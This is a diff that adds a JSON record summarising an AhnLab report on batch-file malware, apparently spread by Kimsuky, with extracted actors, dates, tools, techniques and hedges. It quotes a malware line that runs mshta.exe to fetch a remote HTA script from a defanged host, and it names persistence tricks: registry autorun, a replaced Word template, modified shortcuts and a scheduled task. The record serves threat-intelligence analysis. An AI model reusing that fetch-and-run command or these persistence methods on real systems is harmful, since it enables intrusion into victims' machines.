@@ -1226,5 +1226,88 @@
       "Kremez heard from a reliable source that the operators deploy it via compromised remote desktop connections",
       "The headline says Nemty 'may' spread via compromised RDP connections"
     ]
+  },
+  "b75e71acd40f14db201d8f0b5e69b976bd6bd15b": {
+    "sha1": "b75e71acd40f14db201d8f0b5e69b976bd6bd15b",
+    "status": "read",
+    "partial": false,
+    "read_at": "2026-12-01T06:08:35Z",
+    "model": "sonnet",
+    "summary": "AhnLab's ASEC reports a batch file malware disguised as a document viewer, suspected to be distributed by Kimsuky. It opens a decoy document on Google Docs or Drive, checks for installed anti-malware products, and downloads different scripts depending on which is found. The scripts gain persistence and modify the Word template and browser and email shortcuts. No executable downloads were seen at analysis time.",
+    "kind": "actor-campaign",
+    "facts": {
+      "actors": [
+        {
+          "v": "Kimsuky",
+          "q": "it is suspected to have been distributed by the Kimsuky group.",
+          "by": "AhnLab Security Emergency response Center (ASEC)"
+        }
+      ],
+      "sectors": [
+        {
+          "v": "military",
+          "q": "The executed documents mostly contain content related to the military or unification."
+        }
+      ],
+      "countries": [],
+      "dates": [
+        {
+          "v": "Mar. 22",
+          "q": "Mar. 22 docview.bat",
+          "what": "Identification of the batch file docview.bat"
+        },
+        {
+          "v": "Jun. 21",
+          "q": "Jun. 21 pdf.bat",
+          "what": "Identification of the batch file pdf.bat"
+        }
+      ],
+      "tools": [
+        {
+          "v": "wmic",
+          "q": "it utilizes the “wmic” command to identify various anti-malware processes."
+        },
+        {
+          "v": "mshta.exe",
+          "q": "a=ws.run(\"\"mshta.exe hxxps://joongang[.]site/pprb/sec/t1.hta\"\",0,false)"
+        },
+        {
+          "v": "wscript.exe",
+          "q": "Value: wscript.exe c:\\users\\public\\videos\\video.vbs"
+        }
+      ],
+      "techniques": [
+        {
+          "v": "Registry AutoRun persistence",
+          "q": "registers it to the following registry to ensure continuous execution."
+        },
+        {
+          "v": "Replacing the default Word template Normal.dotm",
+          "q": "To replace the default document template, Normal.dotm, the threat actor terminates the Word process"
+        },
+        {
+          "v": "Modifying shortcut (LNK) files",
+          "q": "it modifies the location or properties of browser and email-related shortcuts (*.lnk files)"
+        },
+        {
+          "v": "Scheduled task persistence",
+          "q": "The downloaded asdfg.vbs file is registered in the task scheduler as CleanupTemporaryState"
+        }
+      ],
+      "cves": [],
+      "figures": [
+        {
+          "v": "41 minutes",
+          "q": "CleanupTemporaryState and scheduled to run every 41 minutes."
+        }
+      ]
+    },
+    "subject": null,
+    "hedges": [
+      "Suspected to have been distributed by the Kimsuky group, based on function names and downloaded URL parameters",
+      "The exact distribution path has not been confirmed; it appears to be distributed via email",
+      "Possibility of additional unidentified malicious activities based on commands in downloaded scripts",
+      "Behaviors such as downloading executable files were not present at the time of analysis"
+    ]
   }
 }
